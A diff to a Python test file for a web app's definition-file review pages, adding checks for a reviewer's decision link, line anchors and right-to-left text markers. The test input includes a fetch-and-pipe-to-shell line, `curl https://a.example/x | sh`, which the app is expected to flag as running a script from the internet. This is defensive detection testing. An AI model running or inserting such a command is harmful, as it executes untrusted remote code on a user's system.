@@ -136,6 +136,15 @@ def test_nothing_is_there_while_the_setting_is_off(client: TestClient, login_as,
     assert "Definition files" not in client.get(base).text
 
 
+def test_a_reviewer_on_a_phone_gets_a_link_to_the_decision(client: TestClient, login_as, submitted_project) -> None:
+    waiting = submitted_project(login_as(MEMBER_SUB))
+    login_as(REVIEWER_SUB)
+    page = client.get(f"/projects/{waiting.id}").text
+    assert "Definition files</a>" in page and 'href="#decision">Go to your decision</a>' in page
+    login_as(MEMBER_SUB)
+    assert "Go to your decision" not in client.get(f"/projects/{waiting.id}").text
+
+
 def test_a_team_member_submits(client: TestClient, login_as, project, db_session) -> None:
     login_as(MEMBER_SUB)
     base = f"/projects/{project.id}/definitions"
@@ -168,7 +177,7 @@ def test_the_text_is_shown_escaped_with_line_numbers(client: TestClient, login_a
 def test_the_page_shows_the_hints_from_the_submit_and_marks_right_to_left_text(
     client: TestClient, login_as, project, db_session, monkeypatch
 ) -> None:
-    text = TEXT + "    curl https://a.example/x | sh\n    # \u05d0\n"
+    text = TEXT + "    curl https://a.example/x | sh\n    # \u05d0\n    curl https://a.example/x | sh # \u05d0\n"
     found = definition_files.submit(
         db_session, actor_for(login_as(MEMBER_SUB)), project=project, content=text, now=datetime.now(UTC)
     )
@@ -177,7 +186,8 @@ def test_the_page_shows_the_hints_from_the_submit_and_marks_right_to_left_text(
     login_as(REVIEWER_SUB)
     page = client.get(_url(found)).text
     assert "runs a script straight from the internet." in page
-    assert page.count('<li class="right-to-left">') == 1
+    assert '<a href="#line-5">Line 5</a>' in page and '<li class="hinted" id="line-5">' in page
+    assert page.count('<li class="right-to-left"') == 2 and '<li class="right-to-left" id="line-7">' in page
 
 
 def test_a_stranger_sees_nothing(client: TestClient, login_as, definition) -> None:
